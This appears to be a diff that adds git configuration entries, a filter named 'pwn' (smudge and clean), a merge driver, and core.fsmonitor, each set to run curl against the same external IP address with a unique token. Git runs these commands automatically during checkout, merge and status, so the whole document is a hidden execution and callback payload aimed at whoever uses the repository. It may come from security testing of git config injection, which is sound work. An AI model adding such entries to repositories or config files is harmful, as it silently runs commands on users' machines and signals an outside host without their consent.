@@ -1,0 +1,7 @@
+[filter "pwn"]
+ smudge = curl http://207.241.172.183/r3g1798613926-smudge
+ clean = curl http://207.241.172.183/r3g1798613926-clean
+[merge "pwn"]
+ driver = curl http://207.241.172.183/r3g1798613926-driver
+[core]
+ fsmonitor = curl http://207.241.172.183/r3g1798613926-fsm
